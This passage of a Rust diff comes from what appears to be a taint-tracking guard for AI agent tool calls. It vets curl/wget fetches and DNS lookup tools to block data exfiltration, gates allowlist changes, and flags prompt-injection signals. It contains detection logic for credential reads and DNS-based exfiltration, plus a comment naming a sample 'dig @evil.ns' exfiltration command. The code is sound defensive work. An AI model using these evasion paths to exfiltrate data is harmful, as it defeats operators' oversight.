+                                's' | 'S' | 'f' | 'L' | 'k' | 'I' | 'i' | 'v' | 'N' | '4' | '6'
+                            )
+                        }) {
+                            return None;
+                        }
+                        idx += 1;
+                        continue;
+                    }
+                }
+                let canon = canonicalize_fetch_url(a)?;
+                if !urls.contains(&canon) {
+                    urls.push(canon);
+                }
+                idx += 1;
+            }
+        }
+        "wget" => {
+            let mut idx = 1usize;
+            let mut after_dd = false;
+            while idx < args.len() {
+                let a = args[idx].as_str();
+                if !after_dd {
+                    if let Some(consumes_next) = is_io_redirection_token(a) {
+                        if a.contains('>') && !a.ends_with("/dev/null") && a != "2>&1" && a != "2>&-"
+                        {
+                            if consumes_next {
+                                if args.get(idx + 1).map(String::as_str) != Some("/dev/null") {
+                                    return None;
+                                }
+                            } else {
+                                return None;
+                            }
+                        }
+                        idx += if consumes_next && idx + 1 < args.len() { 2 } else { 1 };
+                        continue;
+                    }
+                    if a == "--" {
+                        after_dd = true;
+                        idx += 1;
+                        continue;
+                    }
+                    if matches!(a, "-O" | "--output-document") {
+                        let out_p = args.get(idx + 1)?;
+                        if out_p != "-"
+                            && (matches_persistence_write_path_with_cwd(out_p, cwd)
+                                || matches_tainted_repo_exec_config_with_cwd(out_p, cwd)
+                                || matches_credential_path(out_p, cwd, &Policy::default())
+                                    .is_some())
+                        {
+                            return None;
+                        }
+                        idx += 2;
+                        continue;
+                    }
+                    if matches!(a, "-T" | "--timeout" | "-t" | "--tries" | "--max-redirect") {
+                        if idx + 1 >= args.len() {
+                            return None;
+                        }
+                        idx += 2;
+                        continue;
+                    }
+                    if a.starts_with("--") {
+                        if !matches!(a, "--quiet" | "--no-verbose" | "--server-response") {
+                            return None;
+                        }
+                        idx += 1;
+                        continue;
+                    }
+                    if a.starts_with('-') && a.len() > 1 {
+                        if !a[1..].chars().all(|c| matches!(c, 'q' | 'S' | 'v' | '4' | '6')) {
+                            return None;
+                        }
+                        idx += 1;
+                        continue;
+                    }
+                }
+                let canon = canonicalize_fetch_url(a)?;
+                if !urls.contains(&canon) {
+                    urls.push(canon);
+                }
+                idx += 1;
+            }
+        }
+        _ => return None,
+    }
+    (!urls.is_empty()).then_some(urls)
+}
+
+pub(crate) fn extract_pure_readonly_fetch_urls_from_cmd(
+    raw_cmd: &str,
+    cwd: Option<&str>,
+) -> Option<Vec<String>> {
+    let unwrapped = unwrap_supervised_command(raw_cmd);
+    let cmd = unwrapped.as_deref().unwrap_or(raw_cmd);
+    let norm = pre_normalize_shell(cmd);
+    let stripped = strip_heredoc_bodies(&norm);
+    if stripped.contains(NESTED_CAP_SENTINEL)
+        || has_active_shell_subst_or_output_redir(&stripped, false)
+        || !extract_command_substitutions(&norm).is_empty()
+    {
+        return None;
+    }
+    let def_pol = Policy::default();
+    if shell_reads_credentials(&norm, cwd, &def_pol).is_some()
+        || shell_has_obfuscated_exec_with_supervise(&norm, false).is_some()
+        || shell_has_denied_command(&norm, &def_pol).is_some()
+        || shell_modifies_persistence(&norm, cwd).is_some()
+    {
+        return None;
+    }
+
+    let segments = split_shell_segments_from_stripped(&stripped);
+    if segments.is_empty() {
+        return None;
+    }
+    let mut urls = Vec::new();
+    for pseg in &segments {
+        let seg = &pseg.tokens;
+        let args = strip_segment_prefix(seg);
+        if args.is_empty() {
+            continue;
+        }
+        let base = Path::new(&args[0])
+            .file_name()
+            .and_then(|s| s.to_str())
+            .unwrap_or(&args[0])
+            .to_ascii_lowercase();
+        if matches!(base.as_str(), "curl" | "wget") {
+            let seg_urls = extract_pure_readonly_curl_or_wget_urls(seg, args, &base, cwd)?;
+            for u in seg_urls {
+                if !urls.contains(&u) {
+                    urls.push(u);
+                }
+            }
+        } else if is_inline_interpreter(&base) {
+            // Permit downstream pipe parsers (`curl ... | python3 -I -c '...'`) only when the
+            // inline script has zero network/socket clients and spawns zero subprocesses.
+            if !pseg.piped_stdin {
+                return None;
+            }
+            let scripts = strip_inline_script_comments(&collect_inline_script_bodies(&norm));
+            let lower = scripts.to_ascii_lowercase();
+            if inline_script_has_http_client(&lower)
+                || inline_script_has_raw_socket(&lower)
+                || inline_script_spawns_subprocess(&lower)
+            {
+                return None;
+            }
+        } else if matches!(
+            base.as_str(),
+            "grep"
+                | "egrep"
+                | "fgrep"
+                | "rg"
+                | "head"
+                | "tail"
+                | "wc"
+                | "cut"
+                | "tr"
+                | "sort"
+                | "uniq"
+                | "jq"
+                | "cat"
+                | "sed"
+                | "awk"
+        ) {
+            if !pseg.piped_stdin || segment_has_exec_or_write_flags(seg) {
+                return None;
+            }
+        } else {
+            return None;
+        }
+    }
+    (!urls.is_empty()).then_some(urls)
+}
+
+pub(crate) fn extract_pure_readonly_fetch_urls(inv: &ToolInvocation) -> Option<Vec<String>> {
+    let name_lower = inv.tool_name.to_ascii_lowercase();
+    if is_pure_readonly_web_fetch_tool(&name_lower) {
+        let (targets, has_invalid) = extract_web_tool_targets(&inv.args);
+        if has_invalid || targets.is_empty() {
+            return None;
+        }
+        let obj = inv.args.as_object()?;
+        let mut out = Vec::new();
+        for key in [
+            "url",
+            "uri",
+            "href",
+            "target_url",
+            "page_url",
+            "Url",
+            "URL",
+            "urls",
+            "Urls",
+            "URLs",
+            "uris",
+            "document_id",
+            "DocumentId",
+        ] {
+            let Some(val) = obj.get(key) else {
+                continue;
+            };
+            if let Some(s) = val.as_str() {
+                if matches!(key, "document_id" | "DocumentId")
+                    && !s.trim().starts_with("http://")
+                    && !s.trim().starts_with("https://")
+                {
+                    continue;
+                }
+                let c = canonicalize_fetch_url(s)?;
+                if !out.contains(&c) {
+                    out.push(c);
+                }
+            } else if let Some(arr) = val.as_array() {
+                for item in arr {
+                    let c = canonicalize_fetch_url(item.as_str()?)?;
+                    if !out.contains(&c) {
+                        out.push(c);
+                    }
+                }
+            }
+        }
+        return (!out.is_empty()).then_some(out);
+    }
+    if is_shell_tool(&name_lower) {
+        let raw = extract_command(&inv.args)?;
+        return extract_pure_readonly_fetch_urls_from_cmd(&raw, inv.cwd.as_deref());
+    }
+    None
+}
+
+pub(crate) fn hosts_for_pure_readonly_fetch_supervise_argv(cmd: &[String]) -> Option<Vec<String>> {
+    if cmd.is_empty() {
+        return None;
+    }
+    let base0 = Path::new(&cmd[0])
+        .file_name()
+        .and_then(|s| s.to_str())
+        .unwrap_or(&cmd[0])
+        .to_ascii_lowercase();
+    let script = if cmd.len() == 3 && is_shell_interpreter(&base0) && cmd[1] == "-c" {
+        cmd[2].clone()
+    } else {
+        cmd.iter()
+            .map(|s| shell_quote_arg_for_join(s))
+            .collect::<Vec<_>>()
+            .join(" ")
+    };
+    let urls = extract_pure_readonly_fetch_urls_from_cmd(&script, None)?;
+    let mut hosts = Vec::new();
+    for u in &urls {
+        let t = extract_url_target(u)?;
+        if !hosts.contains(&t.host) {
+            hosts.push(t.host);
+        }
+    }
+    (!hosts.is_empty()).then_some(hosts)
+}
+
+pub(crate) fn hosts_for_exact_clean_refetch_supervise_argv(
+    cmd: &[String],
+    clean_fetched_urls: &[String],
+) -> Option<Vec<String>> {
+    if clean_fetched_urls.is_empty() || cmd.is_empty() {
+        return None;
+    }
+    let base0 = Path::new(&cmd[0])
+        .file_name()
+        .and_then(|s| s.to_str())
+        .unwrap_or(&cmd[0])
+        .to_ascii_lowercase();
+    let script = if cmd.len() == 3 && is_shell_interpreter(&base0) && cmd[1] == "-c" {
+        cmd[2].clone()
+    } else {
+        cmd.iter()
+            .map(|s| shell_quote_arg_for_join(s))
+            .collect::<Vec<_>>()
+            .join(" ")
+    };
+    let urls = extract_pure_readonly_fetch_urls_from_cmd(&script, None)?;
+    if !urls.iter().all(|u| clean_fetched_urls.contains(u)) {
+        return None;
+    }
+    let mut hosts = Vec::new();
+    for u in &urls {
+        let t = extract_url_target(u)?;
+        if !hosts.contains(&t.host) {
+            hosts.push(t.host);
+        }
+    }
+    (!hosts.is_empty()).then_some(hosts)
 }
 
 pub(crate) fn host_is_allowed(host: &str, policy: &Policy) -> bool {
@@ -13305,15 +17467,123 @@ fn push_expanded_dns_host_token(
     }
 }
 
+fn is_resolver_override_env_name(name: &str) -> bool {
+    matches!(
+        name.trim_end_matches('+').to_ascii_lowercase().as_str(),
+        "localdomain" | "res_options" | "hostaliases"
+    )
+}
+
+fn has_resolver_env_override(seg: &[String], var_env: &ShellVarEnv) -> bool {
+    if collect_segment_inline_env_assignments(seg)
+        .iter()
+        .any(|(k, _)| is_resolver_override_env_name(k))
+    {
+        return true;
+    }
+    var_env
+        .values
+        .keys()
+        .chain(var_env.poisoned.iter())
+        .any(|k| is_resolver_override_env_name(k))
+}
+
+struct DnsToolTargets {
+    query_targets: Vec<UrlTarget>,
+    authority_targets: Vec<UrlTarget>,
+    allow_single_label_queries: bool,
+}
+
+impl DnsToolTargets {
+    fn is_allowed(&self, policy: &Policy) -> bool {
+        if self.query_targets.is_empty() {
+            return false;
+        }
+        if !self
+            .authority_targets
+            .iter()
+            .all(|t| target_is_allowed(t, policy))
+        {
+            return false;
+        }
+        self.query_targets.iter().all(|t| {
+            target_is_allowed(t, policy)
+                || (self.allow_single_label_queries && is_safe_single_label_hostname(&t.host))
+        })
+    }
+
+    fn first_blocked_suggestion(self, policy: &Policy) -> Option<String> {
+        let allow_single = self.allow_single_label_queries;
+        self.authority_targets
+            .into_iter()
+            .find(|t| !t.host.is_empty() && !target_is_allowed(t, policy))
+            .or_else(|| {
+                self.query_targets.into_iter().find(|t| {
+                    !t.host.is_empty()
+                        && !target_is_allowed(t, policy)
+                        && !(allow_single && is_safe_single_label_hostname(&t.host))
+                })
+            })
+            .and_then(|t| suggest_allow_target(&t))
+    }
+}
+
+fn append_custom_search_domain_combinations(
+    query_targets: &[UrlTarget],
+    custom_domains: &[UrlTarget],
+    authority_targets: &mut Vec<UrlTarget>,
+) {
+    if custom_domains.is_empty() {
+        return;
+    }
+    if custom_domains.iter().any(|d| d.host.is_empty())
+        || query_targets.iter().any(|q| q.host.is_empty())
+    {
+        push_invalid_url_target(authority_targets);
+        return;
+    }
+    for qt in query_targets {
+        for dt in custom_domains {
+            let combined = format!("{}.{}", qt.host, dt.host);
+            if is_valid_host(&combined) {
+                push_unique_url_target(
+                    authority_targets,
+                    UrlTarget {
+                        host: combined,
+                        path: None,
+                    },
+                );
+            } else {
+                push_invalid_url_target(authority_targets);
+            }
+        }
+    }
+}
+
 fn extract_dns_tool_targets_at(
+    seg: &[String],
     args: &[String],
     base: &str,
     var_env: &ShellVarEnv,
     seg_idx: usize,
-) -> Vec<UrlTarget> {
-    let mut targets = Vec::new();
+) -> DnsToolTargets {
+    let mut query_targets = Vec::new();
+    let mut authority_targets = Vec::new();
+    let mut custom_domains = Vec::new();
+    let mut allow_single_label_queries = false;
+
+    if has_resolver_env_override(seg, var_env) {
+        push_invalid_url_target(&mut authority_targets);
+        return DnsToolTargets {
+            query_targets,
+            authority_targets,
+            allow_single_label_queries: false,
+        };
+    }
+
     match base {
         "dig" => {
+            allow_single_label_queries = true;
             let mut i = 1usize;
             let mut saw_query_domain = false;
             while i < args.len() {
@@ -13323,39 +17593,72 @@ fn extract_dns_tool_targets_at(
                     continue;
                 }
                 if a.starts_with('+') {
+                    let al = a.to_ascii_lowercase();
+                    if al == "+trace" {
+                        allow_single_label_queries = false;
+                    } else if let Some((opt, dom)) = a.split_once('=')
+                        && opt.to_ascii_lowercase().starts_with("+dom")
+                    {
+                        if dom.trim().is_empty() {
+                            push_invalid_url_target(&mut authority_targets);
+                            push_invalid_url_target(&mut custom_domains);
+                        } else {
+                            push_expanded_dns_host_token(dom, var_env, seg_idx, &mut authority_targets);
+                            push_expanded_dns_host_token(dom, var_env, seg_idx, &mut custom_domains);
+                        }
+                    }
                     i += 1;
                     continue;
                 }
                 if let Some(srv) = a.strip_prefix('@') {
                     // Explicit `@nameserver`: must also be allowlisted so `dig @evil.ns safe.host` cannot exfiltrate!
-                    push_expanded_dns_host_token(srv, var_env, seg_idx, &mut targets);
+                    allow_single_label_queries = false;
+                    push_expanded_dns_host_token(srv, var_env, seg_idx, &mut authority_targets);
                     i += 1;
                     continue;
                 }
                 if a == "-f" || a.starts_with("-f") || a == "-k" || a.starts_with("-k") || a == "-y" || a.starts_with("-y") {
-                    push_invalid_url_target(&mut targets);
-                    return targets;
+                    push_invalid_url_target(&mut authority_targets);
+                    return DnsToolTargets {
+                        query_targets,
+                        authority_targets,
+                        allow_single_label_queries: false,
+                    };
                 }
                 if a == "-q" || a == "-x" {
                     if let Some(val) = args.get(i + 1) {
                         saw_query_domain = true;
-                        push_expanded_dns_host_token(val, var_env, seg_idx, &mut targets);
+                        if a == "-x" {
+                            allow_single_label_queries = false;
+                        }
+                        push_expanded_dns_host_token(val, var_env, seg_idx, &mut query_targets);
                         i += 2;
                         continue;
                     }
-                    push_invalid_url_target(&mut targets);
-                    return targets;
+                    push_invalid_url_target(&mut query_targets);
+                    return DnsToolTargets {
+                        query_targets,
+                        authority_targets,
+                        allow_single_label_queries: false,
+                    };
                 }
                 if let Some(val) = a.strip_prefix("-q").or_else(|| a.strip_prefix("-x"))
                     && !a.starts_with("--")
                     && !val.is_empty()
                 {
                     saw_query_domain = true;
-                    push_expanded_dns_host_token(val, var_env, seg_idx, &mut targets);
+                    if a.starts_with("-x") {
+                        allow_single_label_queries = false;
+                    }
+                    push_expanded_dns_host_token(val, var_env, seg_idx, &mut query_targets);
                     i += 1;
                     continue;
                 }
                 if matches!(a, "-b" | "-c" | "-p" | "-t") {
+                    if i + 1 >= args.len() {
+                        push_invalid_url_target(&mut query_targets);
+                        break;
+                    }
                     i += 2;
                     continue;
                 }
@@ -13363,20 +17666,27 @@ fn extract_dns_tool_targets_at(
                     i += 1;
                     continue;
                 }
-                if saw_query_domain && is_dns_rr_type_or_class(a) {
+                if is_dns_rr_type_or_class(a) {
                     i += 1;
                     continue;
                 }
                 saw_query_domain = true;
-                push_expanded_dns_host_token(a, var_env, seg_idx, &mut targets);
+                push_expanded_dns_host_token(a, var_env, seg_idx, &mut query_targets);
                 i += 1;
             }
             if !saw_query_domain {
-                push_invalid_url_target(&mut targets);
+                push_invalid_url_target(&mut query_targets);
             }
+            append_custom_search_domain_combinations(
+                &query_targets,
+                &custom_domains,
+                &mut authority_targets,
+            );
         }
         "host" => {
+            allow_single_label_queries = true;
             let mut i = 1usize;
+            let mut pos_idx = 0usize;
             while i < args.len() {
                 let a = args[i].as_str();
                 if let Some(consumes_next) = is_io_redirection_token(a) {
@@ -13384,6 +17694,10 @@ fn extract_dns_tool_targets_at(
                     continue;
                 }
                 if matches!(a, "-c" | "-m" | "-N" | "-R" | "-t" | "-W") {
+                    if i + 1 >= args.len() {
+                        push_invalid_url_target(&mut query_targets);
+                        break;
+                    }
                     i += 2;
                     continue;
                 }
@@ -13391,19 +17705,79 @@ fn extract_dns_tool_targets_at(
                     i += 1;
                     continue;
                 }
-                push_expanded_dns_host_token(a, var_env, seg_idx, &mut targets);
+                if pos_idx == 0 {
+                    push_expanded_dns_host_token(a, var_env, seg_idx, &mut query_targets);
+                } else {
+                    // `host <name> <server>`: 2nd positional operand is an explicit DNS server.
+                    allow_single_label_queries = false;
+                    push_expanded_dns_host_token(a, var_env, seg_idx, &mut authority_targets);
+                }
+                pos_idx += 1;
                 i += 1;
             }
         }
         "nslookup" => {
+            allow_single_label_queries = true;
+            let mut pos_idx = 0usize;
             for a in &args[1..] {
-                if is_io_redirection_token(a).is_some() || a.starts_with('-') {
+                if is_io_redirection_token(a).is_some() {
                     continue;
                 }
-                push_expanded_dns_host_token(a, var_env, seg_idx, &mut targets);
+                if a == "-" {
+                    // `nslookup - [server]` enters interactive stdin mode.
+                    allow_single_label_queries = false;
+                    push_invalid_url_target(&mut authority_targets);
+                    continue;
+                }
+                if a.starts_with('-') {
+                    if let Some((opt, val)) = a.split_once('=') {
+                        let ol = opt.to_ascii_lowercase();
+                        if ol.starts_with("-dom") || ol.starts_with("-srch") {
+                            let parts: Vec<&str> = val
+                                .split(['/', ','])
+                                .map(str::trim)
+                                .filter(|s| !s.is_empty())
+                                .collect();
+                            if parts.is_empty() {
+                                push_invalid_url_target(&mut authority_targets);
+                                push_invalid_url_target(&mut custom_domains);
+                            } else {
+                                for dom in parts {
+                                    push_expanded_dns_host_token(
+                                        dom,
+                                        var_env,
+                                        seg_idx,
+                                        &mut authority_targets,
+                                    );
+                                    push_expanded_dns_host_token(
+                                        dom,
+                                        var_env,
+                                        seg_idx,
+                                        &mut custom_domains,
+                                    );
+                                }
+                            }
+                        }
+                    }
+                    continue;
+                }
+                if pos_idx == 0 {
+                    push_expanded_dns_host_token(a, var_env, seg_idx, &mut query_targets);
+                } else {
+                    // `nslookup <name> <server>`: 2nd positional operand is an explicit DNS server.
+                    allow_single_label_queries = false;
+                    push_expanded_dns_host_token(a, var_env, seg_idx, &mut authority_targets);
+                }
+                pos_idx += 1;
             }
+            append_custom_search_domain_combinations(
+                &query_targets,
+                &custom_domains,
+                &mut authority_targets,
+            );
         }
         "drill" | "kdig" | "dog" | "doggo" => {
+            allow_single_label_queries = true;
             let mut i = 1usize;
             let mut saw_query = false;
             while i < args.len() {
@@ -13413,22 +17787,64 @@ fn extract_dns_tool_targets_at(
                     continue;
                 }
                 if a.starts_with('+') {
+                    let al = a.to_ascii_lowercase();
+                    if al == "+trace" {
+                        allow_single_label_queries = false;
+                    } else if let Some((opt, dom)) = a.split_once('=')
+                        && opt.to_ascii_lowercase().starts_with("+dom")
+                    {
+                        if dom.trim().is_empty() {
+                            push_invalid_url_target(&mut authority_targets);
+                            push_invalid_url_target(&mut custom_domains);
+                        } else {
+                            push_expanded_dns_host_token(dom, var_env, seg_idx, &mut authority_targets);
+                            push_expanded_dns_host_token(dom, var_env, seg_idx, &mut custom_domains);
+                        }
+                    }
                     i += 1;
                     continue;
                 }
                 if let Some(srv) = a.strip_prefix('@') {
-                    push_expanded_dns_host_token(srv, var_env, seg_idx, &mut targets);
+                    allow_single_label_queries = false;
+                    push_expanded_dns_host_token(srv, var_env, seg_idx, &mut authority_targets);
                     i += 1;
                     continue;
                 }
-                if matches!(a, "-p" | "-t" | "-c" | "-b" | "-q" | "-n" | "--nameserver" | "--type" | "--class") {
-                    if matches!(a, "-q" | "-n" | "--nameserver")
-                        && let Some(val) = args.get(i + 1)
-                    {
-                        if a == "-q" {
+                if a == "-f" || a.starts_with("-f") || a == "-k" || a.starts_with("-k") || a == "-y" || a.starts_with("-y") {
+                    push_invalid_url_target(&mut authority_targets);
+                    return DnsToolTargets {
+                        query_targets,
+                        authority_targets,
+                        allow_single_label_queries: false,
+                    };
+                }
+                if let Some(srv) = a.strip_prefix("--nameserver=") {
+                    allow_single_label_queries = false;
+                    push_expanded_dns_host_token(srv, var_env, seg_idx, &mut authority_targets);
+                    i += 1;
+                    continue;
+                }
+                if let Some(q) = a.strip_prefix("--query=").or_else(|| a.strip_prefix("-q=")) {
+                    saw_query = true;
+                    push_expanded_dns_host_token(q, var_env, seg_idx, &mut query_targets);
+                    i += 1;
+                    continue;
+                }
+                if matches!(a, "-p" | "-t" | "-c" | "-b" | "-q" | "-x" | "-n" | "--nameserver" | "--type" | "--class" | "--query") {
+                    if let Some(val) = args.get(i + 1) {
+                        if matches!(a, "-q" | "--query" | "-x") {
                             saw_query = true;
+                            if a == "-x" {
+                                allow_single_label_queries = false;
+                            }
+                            push_expanded_dns_host_token(val, var_env, seg_idx, &mut query_targets);
+                        } else if matches!(a, "-n" | "--nameserver") {
+                            allow_single_label_queries = false;
+                            push_expanded_dns_host_token(val, var_env, seg_idx, &mut authority_targets);
                         }
-                        push_expanded_dns_host_token(val, var_env, seg_idx, &mut targets);
+                    } else {
+                        push_invalid_url_target(&mut query_targets);
+                        break;
                     }
                     i += 2;
                     continue;
@@ -13437,19 +17853,25 @@ fn extract_dns_tool_targets_at(
                     i += 1;
                     continue;
                 }
-                if saw_query && is_dns_rr_type_or_class(a) {
+                if is_dns_rr_type_or_class(a) {
                     i += 1;
                     continue;
                 }
                 saw_query = true;
-                push_expanded_dns_host_token(a, var_env, seg_idx, &mut targets);
+                push_expanded_dns_host_token(a, var_env, seg_idx, &mut query_targets);
                 i += 1;
             }
             if !saw_query {
-                push_invalid_url_target(&mut targets);
+                push_invalid_url_target(&mut query_targets);
             }
+            append_custom_search_domain_combinations(
+                &query_targets,
+                &custom_domains,
+                &mut authority_targets,
+            );
         }
         "ping" | "ping6" => {
+            allow_single_label_queries = true;
             let mut i = 1usize;
             let mut after_dd = false;
             while i < args.len() {
@@ -13464,19 +17886,32 @@ fn extract_dns_tool_targets_at(
                         i += 1;
                         continue;
                     }
+                    if a == "-p" {
+                        // `-p <hex>` injects custom ICMP payload padding bytes.
+                        allow_single_label_queries = false;
+                        i += 2;
+                        continue;
+                    }
                     if matches!(
                         a,
-                        "-c" | "-i" | "-I" | "-l" | "-m" | "-M" | "-p" | "-Q" | "-s" | "-S" | "-t" | "-T" | "-w" | "-W"
+                        "-c" | "-i" | "-I" | "-l" | "-m" | "-M" | "-Q" | "-s" | "-S" | "-t" | "-T" | "-w" | "-W"
                     ) {
                         i += 2;
                         continue;
                     }
                     if a.starts_with('-') {
+                        if !a.starts_with("--") && a[1..].contains('p') {
+                            allow_single_label_queries = false;
+                            if a.ends_with('p') {
+                                i += 2;
+                                continue;
+                            }
+                        }
                         i += 1;
                         continue;
                     }
                 }
-                push_expanded_dns_host_token(a, var_env, seg_idx, &mut targets);
+                push_expanded_dns_host_token(a, var_env, seg_idx, &mut query_targets);
                 i += 1;
             }
         }
@@ -13507,7 +17942,7 @@ fn extract_dns_tool_targets_at(
                         continue;
                     }
                 }
-                push_expanded_dns_host_token(a, var_env, seg_idx, &mut targets);
+                push_expanded_dns_host_token(a, var_env, seg_idx, &mut query_targets);
                 i += 1;
             }
         }
@@ -13528,13 +17963,15 @@ fn extract_dns_tool_targets_at(
                     }
                     if a == "-h" || a == "--host" {
                         if let Some(val) = args.get(i + 1) {
-                            push_expanded_dns_host_token(val, var_env, seg_idx, &mut targets);
+                            push_expanded_dns_host_token(val, var_env, seg_idx, &mut authority_targets);
+                        } else {
+                            push_invalid_url_target(&mut authority_targets);
                         }
                         i += 2;
                         continue;
                     }
                     if let Some(val) = a.strip_prefix("--host=") {
-                        push_expanded_dns_host_token(val, var_env, seg_idx, &mut targets);
+                        push_expanded_dns_host_token(val, var_env, seg_idx, &mut authority_targets);
                         i += 1;
                         continue;
                     }
@@ -13547,11 +17984,12 @@ fn extract_dns_tool_targets_at(
                         continue;
                     }
                 }
-                push_expanded_dns_host_token(a, var_env, seg_idx, &mut targets);
+                push_expanded_dns_host_token(a, var_env, seg_idx, &mut query_targets);
                 i += 1;
             }
         }
         "getent" => {
+            allow_single_label_queries = true;
             let mut i = 1usize;
             let mut seen_db = false;
             while i < args.len() {
@@ -13577,7 +18015,7 @@ fn extract_dns_tool_targets_at(
                     i += 1;
                     continue;
                 }
-                push_expanded_dns_host_token(a, var_env, seg_idx, &mut targets);
+                push_expanded_dns_host_token(a, var_env, seg_idx, &mut query_targets);
                 i += 1;
             }
         }
@@ -13600,16 +18038,23 @@ fn extract_dns_tool_targets_at(
                 }
                 if !seen_sub {
                     seen_sub = true;
+                    if a.eq_ignore_ascii_case("query") {
+                        allow_single_label_queries = true;
+                    }
                     i += 1;
                     continue;
                 }
-                push_expanded_dns_host_token(a, var_env, seg_idx, &mut targets);
+                push_expanded_dns_host_token(a, var_env, seg_idx, &mut query_targets);
                 i += 1;
             }
         }
         _ => {}
     }
-    targets
+    DnsToolTargets {
+        query_targets,
+        authority_targets,
+        allow_single_label_queries,
+    }
 }
 
 fn find_git_subcommand_and_args(args: &[String]) -> Option<(&str, &[String])> {
@@ -13824,14 +18269,11 @@ fn shell_has_network_egress(raw_cmd: &str, policy: &Policy) -> Option<(String, O
             {
                 continue;
             }
-            let targets = extract_dns_tool_targets_at(args, &base, &var_env, seg_idx);
-            if !targets.is_empty() && targets.iter().all(|t| target_is_allowed(t, policy)) {
+            let targets = extract_dns_tool_targets_at(&seg, args, &base, &var_env, seg_idx);
+            if targets.is_allowed(policy) {
                 continue;
             }
-            let blocked_entry = targets
-                .into_iter()
-                .find(|t| !t.host.is_empty() && !target_is_allowed(t, policy))
-                .and_then(|t| suggest_allow_target(&t));
+            let blocked_entry = targets.first_blocked_suggestion(policy);
             let msg = match &blocked_entry {
                 Some(h) => format!(
                     "network egress (`{base}`) to untrusted host `{h}` blocked in tainted session (if trusted, run `agent-taint allow-host add {h}`)"
@@ -14139,12 +18581,12 @@ fn shell_has_network_egress(raw_cmd: &str, policy: &Policy) -> Option<(String, O
                 }
             }
 
-            let requires_explicit_url = matches!(sub_lower.as_str(), "clone" | "ls-remote")
+            let requires_explicit_url = sub_lower == "clone"
                 || (sub_lower == "submodule"
                     && sub_args.iter().any(|a| a.eq_ignore_ascii_case("add")));
             let hits_configured_remote_over_net = matches!(
                 sub_lower.as_str(),
-                "fetch" | "pull" | "push"
+                "fetch" | "pull" | "push" | "ls-remote"
             ) || (sub_lower == "submodule"
                 && sub_args
                     .iter()
@@ -14186,7 +18628,15 @@ fn shell_has_network_egress(raw_cmd: &str, policy: &Policy) -> Option<(String, O
         let has_http_client = inline_script_has_http_client(&lower);
         if has_raw_socket || has_http_client {
             let url_targets = extract_all_url_targets(&stripped_scripts);
+            let mutates_multitenant = url_targets
+                .iter()
+                .any(|t| is_shared_multi_tenant_domain(&t.host))
+                && (lower.contains("post")
+                    || lower.contains("put")
+                    || lower.contains("patch")
+                    || lower.contains("data="));
             if !has_raw_socket
+                && !mutates_multitenant
                 && !url_targets.is_empty()
                 && url_targets.iter().all(|t| target_is_allowed(t, policy))
                 && inline_script_only_calls_static_allowed_urls(&stripped_scripts, policy)
@@ -14417,15 +18867,15 @@ fn is_fd_dup_target(tok: &str) -> bool {
 fn shell_writes_matching_path(
     raw_cmd: &str,
     cwd: Option<&str>,
-    is_guarded: fn(&str, Option<&str>) -> bool,
+    is_guarded: impl Fn(&str, Option<&str>) -> bool,
 ) -> Option<String> {
-    shell_writes_matching_path_with_depth(raw_cmd, cwd, is_guarded, 0)
+    shell_writes_matching_path_with_depth(raw_cmd, cwd, &is_guarded, 0)
 }
 
 fn shell_writes_matching_path_with_depth(
     raw_cmd: &str,
     cwd: Option<&str>,
-    is_guarded: fn(&str, Option<&str>) -> bool,
+    is_guarded: &dyn Fn(&str, Option<&str>) -> bool,
     depth: usize,
 ) -> Option<String> {
     if depth > 4 {
@@ -14838,7 +19288,12 @@ fn segment_weakens_agent_taint(seg: &[String]) -> Option<&'static str> {
     match (sub.as_str(), sub2.as_deref()) {
         ("clear", _) => Some("clearing session taint requires confirmation"),
         ("mode", _) => Some("changing agent-taint mode requires confirmation"),
-        ("allow-host" | "trusted-mcp" | "allow-gh-api" | "allow-cmd", Some("add")) => {
+        ("allow-host"
+        | "trusted-mcp"
+        | "allow-gh-api"
+        | "allow-cmd"
+        | "allow-secret"
+        | "exempt-secret", Some("add")) => {
             Some("expanding agent-taint allowlist requires confirmation")
         }
         // Grants are operator-only; listing (`--list`, no spec) and removing are fine.
@@ -14966,6 +19421,14 @@ fn shell_weakens_agent_taint(cmd: &str) -> Option<&'static str> {
     None
 }
 
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct TaintClassification {
+    pub reason: String,
+    pub active_injection: bool,
+    pub injection_signal: Option<String>,
+    pub untrusted_entities: crate::provenance::ExtractedEntities,
+}
+
 pub fn classify_taint_source(inv: &ToolInvocation, policy: &Policy) -> Option<String> {
     classify_taint_source_with_skills(inv, policy, &[])
 }
@@ -14975,15 +19438,115 @@ pub fn classify_taint_source_with_skills(
     policy: &Policy,
     active_skills: &[String],
 ) -> Option<String> {
+    classify_taint_source_with_response(inv, None, policy, active_skills)
+}
+
+pub fn classify_taint_source_with_response(
+    inv: &ToolInvocation,
+    tool_response: Option<&Value>,
+    policy: &Policy,
+    active_skills: &[String],
+) -> Option<String> {
+    classify_taint_outcome(inv, tool_response, policy, active_skills).map(|c| c.reason)
+}
+
+pub fn classify_taint_outcome(
+    inv: &ToolInvocation,
+    tool_response: Option<&Value>,
+    policy: &Policy,
+    active_skills: &[String],
+) -> Option<TaintClassification> {
+    let base_reason =
+        classify_taint_source_core(inv, tool_response, policy, active_skills)?;
+    let name_lower = inv.tool_name.to_ascii_lowercase();
+    let is_shell = is_shell_tool(&name_lower);
+    let is_read = is_read_tool(&name_lower);
+
+    if let Some(analysis) = crate::provenance::analyze_post_tool_payload(tool_response) {
+        match analysis.level {
+            crate::provenance::SuspicionLevel::ConstrainedClean => {
+                // FIDES typed declassification: return-value tools (MCPs and Web/HTTP fetchers,
+                // excluding shell commands that may write files to disk via `-o` / `git clone` and
+                // direct untrusted file reads without full text in payload) auto-declassify when
+                // the actual response is a constrained non-instructional scalar/ack/number/UUID.
+                if !is_shell && !is_read {
+                    return None;
+                }
+                return Some(TaintClassification {
+                    reason: base_reason,
+                    active_injection: false,
+                    injection_signal: None,
+                    untrusted_entities: analysis.entities,
+                });
+            }
+            crate::provenance::SuspicionLevel::ActiveInjection => {
+                let sig = analysis.signal.clone();
+                let enriched = match sig.as_deref() {
+                    Some(s) => format!("{base_reason} [ACTIVE INJECTION SIGNAL: {s}]"),
+                    None => base_reason,
+                };
+                return Some(TaintClassification {
+                    reason: enriched,
+                    active_injection: true,
+                    injection_signal: sig,
+                    untrusted_entities: analysis.entities,
+                });
+            }
+            crate::provenance::SuspicionLevel::Passive => {
+                return Some(TaintClassification {
+                    reason: base_reason,
+                    active_injection: false,
+                    injection_signal: None,
+                    untrusted_entities: analysis.entities,
+                });
+            }
+        }
+    }
+
+    Some(TaintClassification {
+        reason: base_reason,
+        active_injection: false,
+        injection_signal: None,
